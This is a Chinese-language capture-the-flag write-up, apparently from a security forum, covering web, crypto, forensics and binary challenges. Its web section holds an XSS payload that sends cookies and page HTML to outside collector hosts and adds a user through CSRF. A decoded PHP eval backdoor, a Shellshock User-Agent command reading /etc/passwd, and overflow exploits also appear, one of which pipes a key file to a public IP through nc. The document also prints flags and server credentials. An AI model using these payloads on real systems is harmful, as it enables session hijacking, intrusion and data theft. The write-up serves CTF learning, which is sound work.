+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;div class="form-group"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;label for="inputName"&gt;%u5E10%u53F7%uFF1A&lt;/label&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;input class="form-control" name="name" placeholder="%u5E10%u53F7" id="name" autofocus="" type="text"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;/div&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;div class="form-group"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;label for="inputPass"&gt;%u5BC6%u7801%uFF1A&lt;/label&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;input class="form-control" name="pass" placeholder="%u5BC6%u7801" id="pass" type="password"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;/div&gt;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;button class="btn btn-lg btn-primary btn-block" type="submit"&gt;%u6DFB%u52A0%u7528%u6237&lt;/button&gt;<br>
+&nbsp; &nbsp; &lt;/form&gt;<br>
+&lt;/div&gt;<br>
+&lt;hr&gt;<br>
+&lt;div class="alert alert-info"&gt;%u767B%u5F55%u65E5%u5FD7&lt;/div&gt;</code></pre></div>从上面的页面源码我们可以看出有个添加用户的功能，那么我们利用xss+csrf添加一个账号，然后用这个账号登陆，用ajax写一个添加用户的功能：<div id="code9"><pre><code>(function(){(new Image()).src='http://xssan.com/index.php?do=api&amp;id=DPsDMk&amp;location='+escape((function(){try{return document.location.href}catch(e){return ''}})())+'&amp;toplocation='+escape((function(){try{return top.location.href}catch(e){return ''}})())+'&amp;cookie='+escape((function(){try{return document.cookie}catch(e){return ''}})())+'&amp;opener='+escape((function(){try{return (window.opener &amp;&amp; window.opener.location.href)?window.opener.location.href:''}catch(e){return ''}})());})();<br>
+if(''==1){keep=new Image();keep.src='http://xssan.com/index.php?do=keepsession&amp;id=DPsDMk&amp;url='+escape(document.location)+'&amp;cookie='+escape(document.cookie)};<br>
+var pkav={<br>
+ ajax:function(){<br>
+&nbsp; &nbsp; var xmlHttp;<br>
+&nbsp; &nbsp; try{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;xmlHttp=new XMLHttpRequest();<br>
+&nbsp; &nbsp;}catch (e){<br>
+&nbsp; &nbsp;&nbsp;&nbsp;try{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;xmlHttp=new ActiveXObject("Msxml2.XMLHTTP");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;}catch (e){<br>
+&nbsp; &nbsp;&nbsp; &nbsp; try{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; xmlHttp=new ActiveXObject("Microsoft.XMLHTTP");<br>
+&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp; catch (e){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; return false;<br>
+&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;return xmlHttp;<br>
+ },<br>
+&nbsp;&nbsp;req:function(url,data,method,callback){<br>
+&nbsp; &nbsp;method=(method||"").toUpperCase();<br>
+&nbsp; &nbsp; method=method||"GET";<br>
+&nbsp; &nbsp;data=data||"";<br>
+&nbsp; &nbsp; if(url){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;var a=this.ajax();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;a.open(method,url,true);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;if(method=="POST"){<br>
+&nbsp; &nbsp;&nbsp; &nbsp; a.setRequestHeader("Content-type","application/x-www-form-urlencoded");<br>
+&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp;&nbsp;a.onreadystatechange=function(){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (a.readyState==4 &amp;&amp; a.status==200)<br>
+&nbsp; &nbsp;&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if(callback){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;callback(a.responseText);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp;&nbsp;};<br>
+&nbsp; &nbsp;&nbsp; &nbsp;if((typeof data)=="object"){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;var arr=[];<br>
+&nbsp; &nbsp;&nbsp; &nbsp; for(var i in data){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;arr.push(i+"="+encodeURIComponent(data[i]));<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp; a.send(arr.join("&amp;"));<br>
+&nbsp; &nbsp;&nbsp; &nbsp;}else{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;a.send(data||null);<br>
+&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;}<br>
+ },<br>
+&nbsp;&nbsp;get:function(url,callback){<br>
+&nbsp; &nbsp;this.req(url,"","GET",callback);<br>
+&nbsp;&nbsp;},<br>
+&nbsp;&nbsp;post:function(url,data,callback){<br>
+&nbsp; &nbsp;this.req(url,data,"POST",callback);<br>
+ }<br>
+};<br>
+if(!window.__x){<br>
+&nbsp; &nbsp; pkav.post("http://blacktech.sinaapp.com/test.php","usr=233333&amp;psw="+escape(document.getElementsByTagName('html')[0].innerHTML),function(rs){});<br>
+&nbsp; &nbsp; pkav.post("http://106.120.166.137/web5/adduser","name=username&amp;pass=password",function(rs){});<br>
+&nbsp;&nbsp;window.__x=1;<br>
+}</code></pre></div>用username和password返回首页进行登陆，登陆后成功获得flag：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112007d88efd5576c4e486.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112007d88efd5576c4e486.png" class="size-full visible animated" width="480px"></a></div><br>
+加密解密<br>
+<br>
+第一题<br>
+<br>
+BHUK,LP TGBNHGYT BHUK,LP UYGBN TGBNHGYT BHUK,LP BHUK,LP TGBNHGYT BHUK,LP TGBNHGYT UYGBN<br>
+<br>
+提示：和键盘有关<br>
+<br>
+首先按照空格将整个字符串进行分割：<br>
+<br>
+BHUK,LP<br>
+<br>
+BHUK,LP<br>
+<br>
+TGBNHGYT<br>
+<br>
+BHUK,LP<br>
+<br>
+UYGBN<br>
+<br>
+TGBNHGYT<br>
+<br>
+BHUK,LP<br>
+<br>
+BHUK,LP<br>
+<br>
+TGBNHGYT<br>
+<br>
+BHUK,LP<br>
+<br>
+TGBNHGYT<br>
+<br>
+可以看出来一共有三类:<br>
+<br>
+BHUK,LP<br>
+<br>
+UYGBN<br>
+<br>
+TGBNHGYT<br>
+<br>
+我们在QWERTY键盘上将上面的字符用线画出来：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112008680b9e0a01a653f5.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112008680b9e0a01a653f5.jpg" class="size-full visible animated" width="480px"></a></div><br>
+可以看出：<br>
+<br>
+BHUK,LP&nbsp; &nbsp;：N<br>
+<br>
+UYGBN&nbsp; &nbsp;&nbsp;&nbsp;：C<br>
+<br>
+TGBNHGYT&nbsp;&nbsp;: B<br>
+<br>
+那么，我们将原来的字符串进行解码一下，就得到了flag：<br>
+<br>
+NNBNCBNNBNBC<br>
+<br>
+第二题<br>
+<br>
+小明在服务器上发现了一个奇怪的php文件，初步断定为黑客留下的一句话后门，请分析php文件，找出一句话后门的密码。（密码即为Flag）<br>
+<br>
+解法一：<br>
+<br>
+下载一个shell.php的文件，打开：<div id="code4"><pre><code class="php">&lt;?php<br>
+eval(gzinflate(base64_decode("pZLdSsNAEIXvBd+hTmOzMXTbFC3UGhtFEANWlLZES5OgvauoIFho2jy7s7PJhMSIF5Kbb2fPzs+Z7O8ZiYAmhLAFS9bQzhUQIboUPECKiUQDMSFMkYZIZt+U5nFkYijB0Kh0KfCcp+5wlh+6YaO2H9VFbW2BNK8U2iJJoiOk9Pek4q/ZBTwG481T4HeD3mC9vH79en67fb+fjScPM38aOMvL6erEn6xePm+uLj7u1i669I9qAucL4ZSDesQWC9WwHlGxkZRpwW9t1ikrDCRwAE87dtvm7EphlRQd3taC6AwpIjJ4A4XFkhcQ81uhbZcw6EN20a67mHPHxX8Qc+YQP7vyvxQJIHNBa9usUBMcck5d1kNqEVmZl9CDkmNNnsLIFV3IKnsVRT4OOCQJdRNq76Pzbw==")));<br>
+?&gt;</code></pre></div>由代码可以看出是base64+gzinflate加密，我们把eval替换成echo，就可以看到加密前的代码：<div id="code10"><pre><code>${("#"^"|").("#"^"|").("#"^"|")}=("_"^"=").("!"^"`").("( "^"{").("~"^";").'6'.'4_'.("{"^"?").("~"^";").("?"^"|").("/"^"`").("{"^"?").("~"^";"); ${("#"^"|").("#"^"|")}=("!"^"`").("( "^"{").("("^"[").("~"^";").("|"^".").("*"^"~"); ${("#"^"|").("#"^"|")}(${("#"^"|").("#"^"|").("#"^"|")}("YXNzZXJ0X29wdGlvbnMoQVNTRVJUX1dBUk5JTkcsIDApOw==")); ${("#"^"|").("#"^"|")}(${("#"^"|").("#"^"|").("#"^"|")}(("`"^":").("#"^"{").("&amp;"^"|").("("^"@").("_"^"=").("~"^"=").("]"^":").("+"^"@").("|"^"$")."1".("}"^"?").("+"^"{").("|"^")")."1".("}"^"/").("?"^"]").("&lt;"^"_").("$"^"`").("|"^".").("."^"[").("`"^"/").("("^"~")."96".("`"^"-").("("^"~")."96".("["^":").("{"^"?").("`"^".").("^"^"+").("/"^"`").("("^"~")."9".("_"^".").("-"^"`").("}"^"%").("{"^"-").("@"^"&amp;").(")"^"|")."2".("]"^":").("#"^"[").("$"^"|")."0".("/"^"@").("#"^"[").("`"^"-")."10".("^"^".")));</code></pre></div>中间一段我们用base64解密得到：<br>
+<br>
+assert_options(ASSERT_WARNING, 0);<br>
+<br>
+这句话的作用是让assert不会发出警告，直接去除这段代码运行的话，会直接爆出一句话木马的密码：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112009c5ec69418b751428.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112009c5ec69418b751428.png" class="size-full visible animated" width="480px"></a></div><br>
+解法二：<br>
+<br>
+我们可以把最后一段echo输出：<div id="code11"><pre><code>echo(("`"^":").("#"^"{").("&amp;"^"|").("("^"@").("_"^"=").("~"^"=").("]"^":").("<br>
++"^"@").("|"^"$")."1".("}"^"?").("+"^"{").("|"^")")."1".("}"^"/").("?"^"]").("&lt;<br>
+"^"_").("$"^"`").("|"^".").("."^"[").("`"^"/").("("^"~")."96".("`"^"-").("("^"~").<br>
+"96".("["^":").("{"^"?").("`"^".").("^"^"+").("/"^"`").("("^"~")."9".("_"^".").("<br>
+-"^"`").("}"^"%").("{"^"-").("@"^"&amp;").(")"^"|")."2".("]"^":").("#"^"[").("$"^"<br>
+|")."0".("/"^"@").("#"^"[").("`"^"-")."10".("^"^"."));</code></pre></div>输出之后是：<br>
+<br>
+ZXZhbCgkX1BPU1RbcDRuOV96MV96aDNuOV9qMXVfU2gxX0oxM10p<br>
+<br>
+Base64解密得到：<br>
+<br>
+eval($_POST[p4n9_z1_zh3n9_j1u_Sh1_J13])<br>
+<br>
+flag就是：<br>
+<br>
+p4n9_z1_zh3n9_j1u_Sh1_J13<br>
+第三题<br>
+<br>
+NTU2NJC3ODHHYWJIZ3P4ZWY=<br>
+<br>
+根据最后的等号判断应该是base64加密，但是直接解密有非可见字符，于是我们修改字符的大小写，使得最后输出为可见字符：<div id="code12"><pre><code>__author__="F4nt45i4-ZHG""<br>
+import base64<br>
+s = 'NTU2NJC3ODHHYWJIZ3P4ZWY='<br>
+def dfs(d, t):<br>
+&nbsp; &nbsp; global s<br>
+&nbsp; &nbsp; if d == len(s):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print(base64.b64decode(t))<br>
+&nbsp; &nbsp; else:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;dfs(d + 1, t + s[d])<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if 'A' &lt;= s[d] &lt;= 'Z':<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;dfs(d + 1, t + chr(ord(s[d]) - ord('A') + ord('a')))<br>
+dfs(0, '')<br>
+a = a + 1</code></pre></div>解码后应不包含不可打印字符，于是加个过滤：<div id="code13"><pre><code>with open('out.txt', 'r') as reader:<br>
+&nbsp; &nbsp; for l in reader.readlines():<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if '\\x' not in l:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;print(l)</code></pre></div>最终会有8个符合的字符串，提交后得到正确的flag：<br>
+<br>
+55667788aabbgzxef<br>
+<br>
+第四题<br>
+<br>
+下载地址：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fyunpan.cn%2FcV2ZM7WCX7hRs" target="_blank">http://yunpan.cn/cV2ZM7WCX7hRs</a>，密码:d1a3<br>
+<br>
+下载一个img镜像文件，我们用DiskGenius进行加载，然后使用恢复文件功能对其进行恢复：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/150611201971a4d0a6a64756a9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/150611201971a4d0a6a64756a9.png" class="size-full visible animated" width="480px"></a></div><br>
+发现有两个zip文件，解压后是同样的文件data_encrypted：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112019d2ef2e3660ec3de2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112019d2ef2e3660ec3de2.png" class="size-full visible animated" width="480px"></a></div><br>
+有点像是aes加密，如果需要解密的话我们还要找到aes key，使用aeskeyfind命令：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112019d2ef2e3660ec3de2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112019d2ef2e3660ec3de2.png" class="size-full visible animated" width="480px"></a></div><br>
+一共找到了两个key，分别对data_encrypted文件进行解密，发现第一个是正确的key：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/15061120224ff026e255bac3cc.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/15061120224ff026e255bac3cc.png" class="size-full visible animated" width="480px"></a></div><br>
+Flag是：<br>
+<br>
+flag{245d734b559c6b084b7ecb40596055243e8afdd2}<br>
+<br>
+第五题<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112022228313bcdcdecc7d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112022228313bcdcdecc7d.png" class="size-full visible animated" width="480px"></a></div><br>
+下载之后用StegSolve和pngcheck没有看出来什么异常，IDAT的数据用zlib压缩过了，我们把IDAT的数据提取出来再用zlib解压：<div id="code14"><pre><code>__author__="F4nt45i4-ZHG"<br>
+from zlib import *<br>
+t = open('yeeeeeeeeeeeeees.png', 'rb').read()[0xC57:-12]<br>
+i = 0<br>
+data = b''<br>
+while True:<br>
+&nbsp; &nbsp; if i &gt;= len(t): break<br>
+&nbsp; &nbsp; l = (ord(t[i]) &lt;&lt; 24) + (ord(t[i + 1]) &lt;&lt; 16) + (ord(t[i + 2]) &lt;&lt; 8) + ord(t[i + 3])<br>
+&nbsp; &nbsp; i += 4<br>
+&nbsp; &nbsp; print(t[i:i+4])<br>
+&nbsp; &nbsp; i += 4<br>
+&nbsp; &nbsp; data += t[i:i+l]<br>
+&nbsp; &nbsp; i += l<br>
+&nbsp; &nbsp; i += 4<br>
+with open('160zlibd.txt', 'wb') as f:<br>
+&nbsp; &nbsp; f.write(decompress(data))</code></pre></div>运行之后在最后的地方发现了两段base64的字符串：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112023f6f6777d90c6bd4c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112023f6f6777d90c6bd4c.png" class="size-full visible animated" width="480px"></a></div><br>
+我们写个程序，将base64解码：<br>
+<br>
+__author__="F4nt45i4-ZHG"<br>
+<br>
+import base64<br>
+<br>
+s = '第一段base64'<br>
+<br>
+with open('s1.txt', 'wb') as f:<br>
+<br>
+&nbsp; &nbsp; f.write(base64.b64decode(s))<br>
+<br>
+s = '第二段base64'<br>
+<br>
+with open('s2.txt', 'wb') as f:<br>
+<br>
+&nbsp; &nbsp; f.write(base64.b64decode(s))<br>
+<br>
+用winhex打开解密后的文件：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112023f6f6777d90c6bd4c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112023f6f6777d90c6bd4c.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/150611202415eb3b42a3ccdf6c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/150611202415eb3b42a3ccdf6c.png" class="size-full visible animated" width="480px"></a></div><br>
+像是96x96方程组的矩阵和对应的长度96数组，写个程序解下这个方程组：<div id="code15"><pre><code>__author__="F4nt45i4-ZHG"<br>
+import numpy<br>
+A = []<br>
+with open('s2.txt', 'rb') as reader:<br>
+&nbsp; &nbsp; data = reader.read()<br>
+&nbsp; &nbsp; for i in range(96):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;A.append([])<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;for j in range(96):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;part = data[:4]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;data = data[4:]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;num = ord(part[0]) + (ord(part[1])&lt;&lt;8) + (ord(part[2])&lt;&lt;16) + (ord(part[3])&lt;&lt;24)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;A[i].append(num)<br>
+A = numpy.array(A)<br>
+b = []<br>
+with open('s1.txt', 'rb') as reader:<br>
+&nbsp; &nbsp; data = reader.read()<br>
+&nbsp; &nbsp; for i in range(96):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;part = data[:4]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;data = data[4:]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;num = ord(part[0]) + (ord(part[1])&lt;&lt;8) + (ord(part[2])&lt;&lt;16) + (ord(part[3])&lt;&lt;24)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;b.append(num)<br>
+b = numpy.array(b)<br>
+x = numpy.linalg.solve(A, b)<br>
+s = ''.join(map(lambda x: chr(int(round(x))), x))<br>
+print(s)</code></pre></div>最后输出的结果是<br>
+<br>
+Octave is alsome to solve linear algebra.<br>
+<br>
+flag{fun_w1th_9nG_7rIck_4nd_l1n34i_aLg3Br4}<br>
+<br>
+have fun.<br>
+<br>
+那么flag就是：<br>
+<br>
+flag{fun_w1th_9nG_7rIck_4nd_l1n34i_aLg3Br4}<br>
+<br>
+系统安全<br>
+<br>
+第一题<br>
+<br>
+程序存在溢出漏洞，请发送数据包利用该漏洞读取360_ctf_flag_file文件，数据包内容即为本题答案，以十六进制方式输入，如\x00\x01...<br>
+<br>
+下载文件后，用IDA打开，F5一下，很快定位到parse_packet函数：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/150611202494d1108729e88f87.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/150611202494d1108729e88f87.png" class="size-full visible animated" width="392px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/1506112025803b078cfee27473.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/1506112025803b078cfee27473.png" class="size-full visible animated" width="248px"></a></div><br>
+程序仅仅对type_value=2 做了长度限制，所以在community_name 处存在栈溢出，构造poc可以控制rip，在ida的函数里可以看到一个read_flag_file函数，需要控制rip跳转到该处读取flag：<div id="code16"><pre><code>import socket<br>
+import struct<br>
+result = r""<br>
+data = "301f0201020438"<br>
+data = data.decode("hex")<br>
+data += 24*"A"<br>
+data += struct.pack("&lt;Q", 0x0000000000400824)<br>
+data = data.ljust(0x40, "$")<br>
+data_encode = data.encode("hex")<br>
+for x in range(0, len(data_encode), 2):<br>
+result += r"\x" + data_encode[x:x+2]<br>
+s = socket.socket(socket.AF_INET,socket.SOCK_DGRAM)<br>
+s.sendto(eval('"' + result +'"'), ("127.0.0.1", 161))<br>
+print "Copy this payload: ", result</code></pre></div>最后的shellcode：<div id="code17"><pre><code>\x30\x1f\x02\x01\x02\x04\x38\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x24\x08\x40\x00\x00\x00\x00\x00\x24\x24\x24\x24\x24\x24\x24\x24\x24\x24\x24\x24\x24\x24\x24\x24\x24\x24\x24\x24\x24\x24\x24\x24\x24</code></pre></div>提交获得flag：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/15061120267492b444d20e7299.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/15061120267492b444d20e7299.png" class="size-full visible animated" width="455px"></a></div><br>
+第二题<br>
+<br>
+小明发现当前网站存在Shellshock漏洞，他使用“curl -H 'User-Agent: ...'”这种方式进行读取/etc/passwd<br>
+<br>
+我们修改User-Agent为：<br>
+<br>
+() {:;}; /bin/cat /etc/passwd<br>
+<br>
+然后访问页面，得到flag：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/15061120263753c5d319fef28c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/15061120263753c5d319fef28c.png" class="size-full visible animated" width="404px"></a></div><br>
+第三题<br>
+<br>
+这是一道Android app逆向分析的题目。<br>
+<br>
+选手需要安装 ctf.apk 到模拟器或手机中运行。<br>
+<br>
+通过静态逆向或者动态分析app的方式来获取 secret 的值。<br>
+<br>
+将获得的secret值填入输入框后，点击Pwn按钮<br>
+<br>
+如果正确会提示“Pwned!”<br>
+<br>
+选手最终需要将获取到的secret值提交到系统，由系统判断获取的secret是否正确。<br>
+<br>
+安卓题，gdb单步跟到字符串对比的地方就行了。<div id="code18"><pre><code>=&gt; 0x75020c84:&nbsp;&nbsp;push&nbsp; &nbsp; {r4, lr}<br>
+&nbsp; &nbsp;0x75020c88:&nbsp;&nbsp;mov r4, r0<br>
+&nbsp; &nbsp;0x75020c8c:&nbsp;&nbsp;bl&nbsp;&nbsp;0x75020bf4<br>
+&nbsp; &nbsp;0x75020c90:&nbsp;&nbsp;cmp r0, #5<br>
+&nbsp; &nbsp;0x75020c94:&nbsp;&nbsp;beq 0x75020ca0<br>
+&nbsp; &nbsp;0x75020c98:&nbsp;&nbsp;mov r0, #0<br>
+&nbsp; &nbsp;0x75020c9c:&nbsp;&nbsp;pop {r4, pc}<br>
+&nbsp; &nbsp;0x75020ca0:&nbsp;&nbsp;ldrb&nbsp; &nbsp; r3, [r4]<br>
+&nbsp; &nbsp;0x75020ca4:&nbsp;&nbsp;cmp r3, #102&nbsp; &nbsp; ; 0x66<br>
+&nbsp; &nbsp;0x75020ca8:&nbsp;&nbsp;bne 0x75020c98<br>
+&nbsp; &nbsp;0x75020cac:&nbsp;&nbsp;ldrb&nbsp; &nbsp; r3, [r4, #1]<br>
+&nbsp; &nbsp;0x75020cb0:&nbsp;&nbsp;cmp r3, #97 ; 0x61<br>
+&nbsp; &nbsp;0x75020cb4:&nbsp;&nbsp;bne 0x75020c98<br>
+&nbsp; &nbsp;0x75020cb8:&nbsp;&nbsp;ldrb&nbsp; &nbsp; r3, [r4, #2]<br>
+&nbsp; &nbsp;0x75020cbc:&nbsp;&nbsp;cmp r3, #105&nbsp; &nbsp; ; 0x69<br>
+&nbsp; &nbsp;0x75020cc0:&nbsp;&nbsp;bne 0x75020c98<br>
+&nbsp; &nbsp;0x75020cc4:&nbsp;&nbsp;ldrb&nbsp; &nbsp; r3, [r4, #3]<br>
+&nbsp; &nbsp;0x75020cc8:&nbsp;&nbsp;cmp r3, #116&nbsp; &nbsp; ; 0x74<br>
+&nbsp; &nbsp;0x75020ccc:&nbsp;&nbsp;bne 0x75020c98<br>
+&nbsp; &nbsp;0x75020cd0:&nbsp;&nbsp;ldrb&nbsp; &nbsp; r0, [r4, #4]<br>
+&nbsp; &nbsp;0x75020cd4:&nbsp;&nbsp;subs&nbsp; &nbsp; r3, r0, #104&nbsp; &nbsp; ; 0x68<br>
+&nbsp; &nbsp;0x75020cd8:&nbsp;&nbsp;rsbs&nbsp; &nbsp; r0, r3, #0<br>
+&nbsp; &nbsp;0x75020cdc:&nbsp;&nbsp;adcs&nbsp; &nbsp; r0, r0, r3<br>
+&nbsp; &nbsp;0x75020ce0:&nbsp;&nbsp;pop {r4, pc}</code></pre></div>第四题<br>
+<br>
+常规解法：<br>
+<br>
+用户态程序分析破解<br>
+<br>
+提示：<br>
+<br>
+1）目标：获取/tmp/shopkey的key值，该值即为通过密码。<br>
+<br>
+2）系统有一个server /home/wangyanfeng/shopinfo/shopinfo. 它与/tmp/shopkey文件有相同的owner和group<br>
+<br>
+服务器地址： 54.223.159.33<br>
+<br>
+帐号：ctf<br>
+<br>
+密码：ctf2015ctf<br>
+<br>
+分析程序，发现是个栈溢出。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/150611202732fe971ff20b5988.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/150611202732fe971ff20b5988.png" class="size-full visible animated" width="252px"></a></div><br>
+但是如果此处栈溢出了，那么在getnum 中很容易崩溃。因为s 缓冲区位于局部变量的<br>
+<br>
+较低位置，s 溢出会覆盖其它局部变量，造成崩溃。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1506/150611202732fe971ff20b5988.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1506/150611202732fe971ff20b5988.png" class="size-full visible animated" width="252px"></a></div><br>
+分析发现s 溢出覆盖的局部变量第一个为v4，只要保证覆盖v4 后将v4 修改为一个较小<br>
+<br>
+值，getnum 就不会崩溃。<br>
+<br>
+之后程序运行到返回地址，因为程序导入了system，所以直接构造一个system。不过<br>
+<br>
+由于程序为将fd 重定向到标准输入、标准输出。而且fd 的值是不固定的。最后选择执行<br>
+<br>
+“cat /tmp/shopkey | nc ip port”的方式将flag 反弹到一台公网主机上。<br>
+<br>
+完整的利用代码如下：<div id="code5"><pre><code class="cpp">#include &lt;sys/types.h&gt;<br>
+#include &lt;sys/socket.h&gt;<br>
+#include &lt;sys/un.h&gt;<br>
+#include &lt;unistd.h&gt;<br>
+#include &lt;stdlib.h&gt;<br>
+#include &lt;stdio.h&gt;<br>
+int main()<br>
+{<br>
+&nbsp; &nbsp; /* create a socket */<br>
+&nbsp; &nbsp; int sockfd = socket(AF_UNIX, SOCK_STREAM, 0);<br>
+&nbsp; &nbsp; struct sockaddr_un address;<br>
+&nbsp; &nbsp; address.sun_family = AF_UNIX;<br>
+&nbsp; &nbsp; strcpy(address.sun_path, "/home/wangyanfeng/shopinfo/si-socket");<br>
+&nbsp; &nbsp; /* connect to the server */<br>
+&nbsp; &nbsp; int result = connect(sockfd, (struct sockaddr *)&amp;address, sizeof(address));<br>
+&nbsp; &nbsp; if(result == -1)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;perror("connect failed: ");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit(1);<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; write(sockfd, "\x6f\x00\x00\x00", 4);<br>
+&nbsp; &nbsp; char data[] = "aaaaaaaaaaaaaaaaaaacat /tmp/shopkey | nc 198.11.177.100 1234;aaaaaaaaaaaaaaaaaaaaabbbbccccdddd";<br>
+&nbsp; &nbsp; data[16] = 1;<br>
+&nbsp; &nbsp; data[80]=0x70;<br>
